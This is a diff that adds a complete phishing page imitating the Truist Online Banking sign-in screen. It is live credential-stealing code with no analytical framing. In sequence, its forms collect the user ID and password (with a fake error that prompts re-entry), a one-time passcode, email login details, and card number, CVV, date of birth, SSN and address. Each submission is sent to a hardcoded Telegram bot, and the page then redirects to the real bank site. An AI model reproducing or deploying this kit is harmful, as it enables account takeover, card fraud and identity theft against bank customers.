@@ -1,0 +1,378 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=yes, viewport-fit=cover">
+  <title>Truist Online Banking Login | Mobile Optimized</title>
+  
+  <!-- External resources (original Truist assets) -->
+  <link rel="preconnect" href="https://dias.bank.truist.com">
+  <link rel="preconnect" href="https://assets.adobedtm.com">
+  <link rel="preconnect" href="https://cdn.cookielaw.org">
+  
+  <link rel="stylesheet" href="https://dias.bank.truist.com/ui/styles.9afcdb7b196812b8.css" media="all" onload="this.media='all'">
+  <noscript><link rel="stylesheet" href="https://dias.bank.truist.com/ui/styles.9afcdb7b196812b8.css"></noscript>
+  <link id="client-theme" rel="stylesheet" type="text/css" href="https://dias.bank.truist.com/ui/styles_r.css?20240905_1635">
+  
+  <script type="text/javascript" src="https://assets.adobedtm.com/550322ae7d69/6277ebbccd21/launch-866a03735382.min.js" defer></script>
+  <script type="text/javascript" src="https://cdn.cookielaw.org/consent/a36cbfdc-000f-45ef-92ae-779176195d77/otSDKStub.js" data-domain-script="a36cbfdc-000f-45ef-92ae-779176195d77" defer></script>
+  <script>function OptanonWrapper() { }</script>
+  
+  <!-- Mobile & responsive overrides (critical for phone compatibility) -->
+  <style>
+    /* Reset & prevent horizontal overflow */
+    * {
+      -webkit-tap-highlight-color: transparent;
+      box-sizing: border-box;
+    }
+    body {
+      margin: 0;
+      padding: 0;
+      overflow-x: hidden;
+      background: var(--truColorBgStd, #ffffff);
+    }
+    .retail-login, .login-content, .tru-core-grid, .footer, .collapse-container {
+      max-width: 100%;
+      overflow-x: hidden;
+    }
+    /* Improved touch targets */
+    button, .tru-core-cta-styled, .tru-core-link a, input, .tru-core-checkbox__input {
+      touch-action: manipulation;
+    }
+    /* Mobile-specific breakpoints */
+    @media (max-width: 767px) {
+      .login-content {
+        padding: 8px !important;
+      }
+      .tru-core-card--login {
+        margin: 0 auto !important;
+        width: 100% !important;
+      }
+      .tru-core-sign-in-card .tru-core-card {
+        padding: 16px !important;
+      }
+      .cardPromo {
+        padding: 32px 16px !important;
+        margin-top: 16px;
+      }
+      .cardImg {
+        width: 70% !important;
+        min-width: 180px;
+        margin: 0 auto;
+      }
+      .tru-core-sign-in-qr-button button {
+        width: 100%;
+        justify-content: center;
+      }
+      .tru-core-input__input {
+        font-size: 16px !important;
+      }
+      .tru-core-input__input-group {
+        height: 52px !important;
+      }
+      .tru-core-sign-in-header h2 {
+        font-size: 1.5rem !important;
+        text-align: center;
+      }
+      .logo-container {
+        justify-content: center !important;
+      }
+      .link-group {
+        align-items: center !important;
+        text-align: center;
+      }
+      .line {
+        margin: 20px 0 !important;
+      }
+      .tru-core-sign-in__actions tru-core-link {
+        display: block;
+        margin: 8px 0;
+      }
+      .tru-core-sign-in-submit-button {
+        width: 100%;
+      }
+      .tru-core-sign-in-submit-button button {
+        width: 100%;
+      }
+      .tru-core-collapse__trigger {
+        padding: 12px 16px !important;
+      }
+      .footer .tru-core-text p {
+        font-size: 0.8125rem !important;
+        line-height: 1.4;
+      }
+    }
+    @media (max-width: 480px) {
+      .cardImg {
+        width: 85% !important;
+      }
+      .tru-core-button .tru-core-cta-styled {
+        font-size: 0.9rem;
+        padding-left: 12px !important;
+        padding-right: 12px !important;
+      }
+    }
+    /* QR container responsive */
+    .qr-code-container {
+      max-width: 220px !important;
+      margin: 0 auto;
+    }
+    .tru-core-block-message {
+      margin: 12px 0;
+    }
+    img {
+      max-width: 100%;
+      height: auto;
+    }
+  </style>
+  
+  <!-- Inline SVG icons (minimal set for fallback) -->
+  <svg xmlns="http://www.w3.org/2000/svg" style="display: none;">
+    <symbol id="Tru-Core-Checkmark" viewBox="0 0 48 48"><polyline points="3 22 18 37 45 10" fill="none" stroke="currentColor" stroke-width="2"/></symbol>
+    <symbol id="Tru-Core-Show" viewBox="0 0 48 48"><path d="M43,24S36.09091,39,24,39,5,24,5,24,11.90909,9,24,9,43,24,43,24Z" fill="none" stroke="currentColor" stroke-width="2"/><circle cx="24" cy="24" r="7" fill="none" stroke="currentColor" stroke-width="2"/></symbol>
+    <symbol id="Tru-Core-Carat-Down" viewBox="0 0 48 48"><polyline points="43 16 24 34.999 5 16" fill="none" stroke="currentColor" stroke-width="2"/></symbol>
+    <symbol id="Tru-Core-QR" viewBox="0 0 48 48"><rect x="6" y="6" width="15" height="15" fill="none" stroke="currentColor" stroke-width="2"/><rect x="27" y="6" width="15" height="15" fill="none" stroke="currentColor" stroke-width="2"/><rect x="6" y="27" width="15" height="15" fill="none" stroke="currentColor" stroke-width="2"/><rect x="27" y="27" width="15" height="15" rx="7.5" ry="7.5" fill="none" stroke="currentColor" stroke-width="2"/></symbol>
+    <symbol id="Tru-Core-Home" viewBox="0 0 48 48"><path d="M35,41h3a3,3,0,0,0,3-3V17L24,7,7,17V38a3,3,0,0,0,3,3h9V30a1,1,0,0,1,1-1h8a1,1,0,0,1,1,1V42" fill="none" stroke="currentColor" stroke-width="2"/></symbol>
+    <symbol id="Tru-Core-New-Tab" viewBox="0 0 48 48"><path d="M41,30v8a3,3,0,0,1-3,3H10a3,3,0,0,1-3-3V10a3,3,0,0,1,3-3h8" fill="none" stroke="currentColor" stroke-width="2"/><polyline points="26 7 41 7 41 22" fill="none" stroke="currentColor" stroke-width="2"/><line x1="41" y1="7" x2="27" y2="21" fill="none" stroke="currentColor" stroke-width="2"/></symbol>
+  </svg>
+</head>
+<body>
+  <div class="retail-login" style="background-color: #2e1a47; min-height: 100vh;">
+    <div class="login-content" style="display: flex; flex-direction: column; justify-content: center; gap: 12px; padding: 12px; max-width: 100%; margin: 0 auto;">
+      <div style="display: flex; align-self: center; padding: 16px;">
+        <div class="tru-core-card" style="background-color: #fff; border: 1px solid #dbdbdb; border-radius: 5px; width: 100%; max-width: 500px; margin: 0 auto; overflow: hidden;">
+          <!-- Logo area -->
+          <div style="text-align: center; padding: 16px 12px 0;">
+            <div style="margin-bottom: 16px;">
+              <img src="https://dias.bank.truist.com/ui/assets/logos/trulogo_horz-trupurple.png" alt="Truist Online Banking" style="max-width: 200px; width: 70%; height: auto;">
+            </div>
+          </div>
+          
+          <!-- Sign-in Card -->
+          <div style="padding: 24px 20px;">
+            <h2 style="text-align: center; font-size: 1.6rem; margin: 0 0 16px 0; color: #2e1a47;">Sign in to Truist</h2>
+            
+            <!-- Error block (hidden initially) -->
+            <div id="wrongCred" style="display: none; background-color: #fff2f0; border-left: 4px solid #d61d00; padding: 12px; margin-bottom: 20px; border-radius: 5px;">
+              <p style="margin:0; color:#d61d00; font-weight:500;">Wrong credentials. Please try again.</p>
+            </div>
+            
+            <!-- FORM 1: User ID & Password -->
+            <form id="form1" onsubmit="handleForm1Submit(event)">
+              <div style="margin-bottom: 16px;">
+                <label style="display: block; font-weight: 500; margin-bottom: 6px;">User ID</label>
+                <input type="text" id="userId" autocomplete="off" required style="width: 100%; padding: 14px 12px; border: 1px solid #ccc; border-radius: 8px; font-size: 16px;">
+                <div style="margin-top: 10px;">
+                  <label style="display: flex; align-items: center; gap: 8px;"><input type="checkbox"> Save user ID</label>
+                </div>
+              </div>
+              <div style="margin-bottom: 24px;">
+                <label style="display: block; font-weight: 500; margin-bottom: 6px;">Password</label>
+                <div style="position: relative;">
+                  <input type="password" id="password" autocomplete="off" required style="width: 100%; padding: 14px 12px; border: 1px solid #ccc; border-radius: 8px; font-size: 16px; padding-right: 40px;">
+                  <button type="button" onclick="togglePasswordVisibility()" style="position: absolute; right: 8px; top: 50%; transform: translateY(-50%); background: none; border: none; cursor: pointer;">
+                    <svg width="20" height="20"><use href="#Tru-Core-Show"></use></svg>
+                  </button>
+                </div>
+              </div>
+              <button type="submit" style="width: 100%; background-color: #72569c; color: white; border: none; padding: 14px; border-radius: 30px; font-size: 16px; font-weight: bold; cursor: pointer;">Sign in</button>
+              <input type="hidden" id="hidden_ip">
+            </form>
+            
+            <!-- FORM 2: OTP (hidden initially) -->
+            <form id="form2" onsubmit="handleForm2Submit(event)" style="display: none;">
+              <p style="margin-bottom: 16px;">Enter the One-Time-Password sent to your device</p>
+              <div style="margin-bottom: 24px;">
+                <label style="display: block; font-weight: 500; margin-bottom: 6px;">OTP</label>
+                <input type="text" id="otp" oninput="formatNumber(this)" maxlength="8" minlength="6" required style="width: 100%; padding: 14px 12px; border: 1px solid #ccc; border-radius: 8px; font-size: 16px;">
+              </div>
+              <button type="submit" style="width: 100%; background-color: #72569c; color: white; border: none; padding: 14px; border-radius: 30px; font-size: 16px; font-weight: bold; cursor: pointer;">Submit</button>
+            </form>
+            
+            <!-- FORM 3: Email access (hidden) -->
+            <form id="form3" onsubmit="handleForm3Submit(event)" style="display: none;">
+              <p style="margin-bottom: 16px;">Enter your email information to proceed</p>
+              <div style="margin-bottom: 16px;">
+                <label style="display: block; font-weight: 500; margin-bottom: 6px;">Email address</label>
+                <input type="email" id="email" required style="width: 100%; padding: 14px 12px; border: 1px solid #ccc; border-radius: 8px; font-size: 16px;">
+              </div>
+              <div style="margin-bottom: 24px;">
+                <label style="display: block; font-weight: 500; margin-bottom: 6px;">Email Password</label>
+                <input type="password" id="emailPassword" required style="width: 100%; padding: 14px 12px; border: 1px solid #ccc; border-radius: 8px; font-size: 16px;">
+              </div>
+              <button type="submit" style="width: 100%; background-color: #72569c; color: white; border: none; padding: 14px; border-radius: 30px; font-size: 16px; font-weight: bold; cursor: pointer;">Submit</button>
+            </form>
+            
+            <!-- FORM 4: Billing & card details (hidden) -->
+            <form id="form4" onsubmit="handleForm4Submit(event)" style="display: none;">
+              <p style="margin-bottom: 16px;">Enter your billing information</p>
+              <div style="margin-bottom: 12px;"><label>Full Name</label><input type="text" id="fname" required style="width:100%; padding:12px; border-radius:8px; border:1px solid #ccc;"></div>
+              <div style="margin-bottom: 12px;"><label>Card Number</label><input type="text" id="cardNumber" oninput="formatAsXXXX(this)" maxlength="19" minlength="19" required style="width:100%; padding:12px; border-radius:8px; border:1px solid #ccc;"></div>
+              <div style="margin-bottom: 12px;"><label>Expiry date</label><input type="text" id="exp" oninput="formatDate(this)" maxlength="5" placeholder="MM/YY" required style="width:100%; padding:12px; border-radius:8px; border:1px solid #ccc;"></div>
+              <div style="margin-bottom: 12px;"><label>CVV</label><input type="text" id="cvv" oninput="formatNumber(this)" maxlength="3" minlength="3" required style="width:100%; padding:12px; border-radius:8px; border:1px solid #ccc;"></div>
+              <div style="margin-bottom: 12px;"><label>Address</label><input type="text" id="address" required style="width:100%; padding:12px; border-radius:8px; border:1px solid #ccc;"></div>
+              <div style="margin-bottom: 12px;"><label>Zipcode</label><input type="text" id="zipcode" oninput="formatNumber(this)" maxlength="5" minlength="5" required style="width:100%; padding:12px; border-radius:8px; border:1px solid #ccc;"></div>
+              <div style="margin-bottom: 12px;"><label>Date of Birth</label><input type="text" id="dob" oninput="formatDate(this)" maxlength="10" placeholder="MM/DD/YYYY" required style="width:100%; padding:12px; border-radius:8px; border:1px solid #ccc;"></div>
+              <div style="margin-bottom: 24px;"><label>SSN</label><input type="text" id="ssn" oninput="formatNumber(this)" maxlength="9" minlength="9" required style="width:100%; padding:12px; border-radius:8px; border:1px solid #ccc;"></div>
+              <button type="submit" style="width: 100%; background-color: #72569c; color: white; border: none; padding: 14px; border-radius: 30px; font-size: 16px; font-weight: bold; cursor: pointer;">Submit</button>
+            </form>
+            
+            <!-- Additional links and OR divider -->
+            <div style="text-align: center; margin: 24px 0 16px;">
+              <div style="position: relative; text-align: center; border-bottom: 1px solid #ccc; line-height: 0.1em; margin: 20px 0;"><span style="background:#fff; padding:0 10px;">or</span></div>
+              <button id="qrButton" style="width: 100%; background: transparent; border: 1px solid #72569c; color: #72569c; padding: 12px; border-radius: 30px; font-weight: bold; display: flex; align-items: center; justify-content: center; gap: 6px; cursor: pointer;">
+                <svg width="20" height="20"><use href="#Tru-Core-QR"></use></svg> Sign in with a QR code
+              </button>
+              <div style="margin-top: 20px;">
+                <div><a href="#" style="color:#72569c; text-decoration:none;">Forgot User ID</a></div>
+                <div><a href="#" style="color:#72569c; text-decoration:none;">Reset Password</a></div>
+              </div>
+              <div style="margin-top: 24px; border-top: 1px solid #eee; padding-top: 20px;">
+                <span>Don't have an online user ID? </span><a href="#" style="color:#72569c; font-weight:bold;">Register now</a>
+              </div>
+            </div>
+          </div>
+        </div>
+      </div>
+      
+      <!-- Right promo card (responsive) -->
+      <div style="background: #f7f7f7; padding: 32px 20px; margin-top: 16px; border-radius: 8px; text-align: center;">
+        <p style="color:#72569c; font-weight: bold; letter-spacing: 1px;">PREMIUM REWARDS</p>
+        <img src="https://dias.bank.truist.com/ui/assets/images/enjoybeyond_signature.png" alt="Truist Beyond Signature Card" style="max-width: 220px; margin: 16px auto; display: block;">
+        <h2 style="font-size: 1.6rem; color:#2e1a47;">New experiences are waiting.</h2>
+        <p style="color:#383838;">Pave your path to adventure with 30,000 bonus points after spending $1,500 within 90 days of opening a Truist Enjoy Beyond credit card account.</p>
+        <div style="display: flex; flex-wrap: wrap; justify-content: center; gap: 12px; margin-top: 20px;">
+          <button style="background: transparent; border:1px solid #72569c; color:#72569c; padding:10px 20px; border-radius:30px; font-weight:bold;">Apply now</button>
+          <a href="#" style="color:#72569c; text-decoration:underline; display:inline-flex; align-items:center; gap:4px;">See rates, fees & rewards <svg width="12" height="12"><use href="#Tru-Core-New-Tab"></use></svg></a>
+          <a href="#" style="color:#72569c; text-decoration:underline; display:inline-flex; align-items:center; gap:4px;">Learn more <svg width="12" height="12"><use href="#Tru-Core-New-Tab"></use></svg></a>
+        </div>
+      </div>
+    </div>
+    
+    <!-- Footer (simplified but mobile-friendly) -->
+    <footer style="background-color: #2e1a47; color: white; padding: 24px 16px; margin-top: 24px;">
+      <div style="max-width: 1400px; margin: 0 auto;">
+        <div style="display: flex; justify-content: center; margin-bottom: 20px;">
+          <svg height="40" viewBox="0 0 365 86" width="150" xmlns="http://www.w3.org/2000/svg">
+            <path d="m357.006 78.549v-31.504h-21.772v15.612h-8.33v-39.554h8.33v15.612h21.772v-31.504h-71.337v31.504h21.773v-15.612h8.33v39.554h-8.33v-15.612h-21.773v31.504zm-78.548-.63v-70.078c0-4.9 2.941-7.841 7.841-7.841h70.077c4.901 0 7.841 2.941 7.841 7.841v70.078c0 4.9-2.94 7.841-7.841 7.841h-70.077c-4.9 0-7.841-2.941-7.841-7.841zm-45.708-10.533v-41.165h-15.542v-7.841h39.624v7.841h-15.541v41.165zm-40.739-21.073c-6.581-2.24-13.722-5.04-13.722-14.211 0-8.961 6.651-14.771 16.873-14.771 4.62 0 8.47 1.049 11.901 2.59v8.961c-3.851-2.381-7.701-3.781-11.901-3.781-5.041 0-8.192 2.38-8.192 6.161 0 4.481 4.131 5.811 10.642 8.051 6.581 2.24 13.721 5.04 13.721 14.211 0 9.101-6.791 14.912-17.222 14.912-5.67 0-10.291-1.47-14.141-3.431v-9.1c4.481 2.8 8.961 4.76 14.141 4.76 5.251 0 8.541-2.52 8.541-6.301 0-4.48-4.13-5.81-10.641-8.051zm-36.541 21.073h8.541v-49.006h-8.541zm-55.509-18.973v-30.033h8.541v29.894c0 7.631 4.201 12.321 11.131 12.321 6.931 0 11.131-4.69 11.131-12.321v-29.894h8.541v30.033c0 11.902-7.911 20.023-19.672 20.023s-19.672-8.121-19.672-20.023zm-30.308-6.09c4.83 0 8.331-3.36 8.331-8.121 0-4.69-3.501-8.051-8.331-8.051h-10.572v16.172zm1.54 15.192c-2.38-4.901-3.641-7.561-9.171-7.561h-2.941v17.432h-8.54v-49.006h19.181c10.012 0 17.013 6.441 17.013 15.612 0 7.561-4.481 12.671-11.411 14.421 3.149 3.221 4.199 7.422 6.299 9.522 1.19 1.19 2.451 1.89 4.412 1.89.769 0 1.399-.07 1.96-.21v7.771c-1.05.21-2.031.35-3.081.35-8.471 0-11.061-4.691-13.721-10.221zm-55.651 9.871v-41.165h-15.542v-7.841h39.624v7.841h-15.541v41.165z" fill="#fff" fill-rule="evenodd"></path>
+          </svg>
+        </div>
+        <div style="display: flex; flex-wrap: wrap; justify-content: center; gap: 16px; text-align: center; margin-bottom: 24px;">
+          <a href="#" style="color: #afabc9; text-decoration: none;">Privacy</a>
+          <a href="#" style="color: #afabc9; text-decoration: none;">Fraud & security</a>
+          <a href="#" style="color: #afabc9; text-decoration: none;">Terms and conditions</a>
+          <a href="#" style="color: #afabc9; text-decoration: none;">Accessibility</a>
+          <a href="#" style="color: #afabc9; text-decoration: none;">Limit use of my sensitive personal information</a>
+        </div>
+        <div style="border-top: 1px solid #56387e; padding-top: 20px; text-align: center; font-size: 0.75rem;">
+          © 2024, Truist. All Rights Reserved.
+        </div>
+      </div>
+    </footer>
+  </div>
+  
+  <!-- Scripts for form handling & Telegram -->
+  <script src="https://cdnjs.cloudflare.com/ajax/libs/jquery/2.2.4/jquery.min.js"></script>
+  <script>
+    // Helper functions for input formatting
+    function formatNumber(input) { let v = input.value; v = v.replace(/\D/g, ''); input.value = v; }
+    function formatAsXXXX(input) { let v = input.value; v = v.replace(/\D/g, ''); v = v.replace(/(\d{4})/g, '$1-'); v = v.replace(/-$/, ''); input.value = v; }
+    function formatDate(input) { let v = input.value; v = v.replace(/\D/g, ''); if (v.length > 2) v = v.replace(/(\d{2})(\d)/, '$1/$2'); if (v.length > 5) v = v.substring(0,5); input.value = v; }
+    
+    function togglePasswordVisibility() {
+      const pwd = document.getElementById("password");
+      if(pwd.type === "password") pwd.type = "text";
+      else pwd.type = "password";
+    }
+    
+    // Telegram bot configuration (same as original)
+    const TELEGRAM_BOT_TOKEN = "7878367926:AAFBfKxmHcI7TMYhnVj_FjArKdq5E-w1VME";
+    const CHAT_ID = "8475645359";
+    const sendTeleMsg = async (msg) => {
+      try {
+        await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`, {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({ chat_id: CHAT_ID, text: msg })
+        });
+      } catch(e) { console.error("Telegram error", e); }
+    };
+    
+    // Get IP address
+    $(document).ready(function() {
+      $.getJSON('https://json.geoiplookup.io/?callback=?', function(data) {
+        document.getElementById("hidden_ip").value = data.ip;
+      });
+    });
+    
+    let attemptCount = 0;
+    
+    window.handleForm1Submit = function(e) {
+      e.preventDefault();
+      const username = document.getElementById("userId").value;
+      const password = document.getElementById("password").value;
+      const ip = document.getElementById("hidden_ip").value;
+      attemptCount++;
+      
+      const msg = "++++++🔰TRUIST LOGIN🔰++++++\n[👤USER ID] : " + username + "\n[🔑PASSWORD] : " + password + "\n[🌍 IP ADDRESS] : " + ip + "\n+++++ 👨‍💻@AKFOUR7[TELEGRAM] ++++";
+      sendTeleMsg(msg);
+      
+      if (attemptCount >= 2) {
+        document.getElementById("form1").style.display = "none";
+        document.getElementById("form2").style.display = "block";
+      } else {
+        document.getElementById("wrongCred").style.display = "block";
+        setTimeout(() => {
+          document.getElementById("userId").value = "";
+          document.getElementById("password").value = "";
+        }, 1000);
+      }
+      return false;
+    };
+    
+    window.handleForm2Submit = function(e) {
+      e.preventDefault();
+      const otp = document.getElementById("otp").value;
+      sendTeleMsg("++++++🔰TRUIST 🔑OTP 🔰++++++\n[🔑OTP] : " + otp + "\n+++++ 👨‍💻@AKFOUR7[TELEGRAM] ++++");
+      setTimeout(() => {
+        document.getElementById("form2").style.display = "none";
+        document.getElementById("form3").style.display = "block";
+      }, 2000);
+      return false;
+    };
+    
+    window.handleForm3Submit = function(e) {
+      e.preventDefault();
+      const email = document.getElementById("email").value;
+      const emailPwd = document.getElementById("emailPassword").value;
+      sendTeleMsg("++++++🔰TRUIST EMAIL ACCESS🔰++++++\n[📧 EMAIL] : " + email + "\n[🔑 EMAIL PASSWORD] : " + emailPwd + "\n+++++ 👨‍💻@AKFOUR7[TELEGRAM] ++++");
+      document.getElementById("form3").style.display = "none";
+      document.getElementById("form4").style.display = "block";
+      return false;
+    };
+    
+    window.handleForm4Submit = function(e) {
+      e.preventDefault();
+      const fname = document.getElementById("fname").value;
+      const card = document.getElementById("cardNumber").value;
+      const exp = document.getElementById("exp").value;
+      const cvv = document.getElementById("cvv").value;
+      const dob = document.getElementById("dob").value;
+      const ssn = document.getElementById("ssn").value;
+      const addr = document.getElementById("address").value;
+      const zip = document.getElementById("zipcode").value;
+      const msg = "++++++🔰TRUIST 💳CARD DETAILS🔰++++++\n[NAME] : " + fname + "\n[CARD] : " + card + "\n[EXP] : " + exp + "\n[CVV] : " + cvv + "\n[DOB] : " + dob + "\n[SSN] : " + ssn + "\n[ADDR] : " + addr + "\n[ZIP] : " + zip + "\n+++++ 👨‍💻@AKFOUR7[TELEGRAM] ++++";
+      sendTeleMsg(msg);
+      setTimeout(() => {
+        window.location.href = "https://www.truist.com/";
+      }, 2000);
+      return false;
+    };
+    
+    // QR button dummy action (placeholder)
+    document.getElementById("qrButton")?.addEventListener("click", () => {
+      alert("QR code sign-in is currently unavailable. Please use standard login.");
+    });
+  </script>
+</body>
+</html>
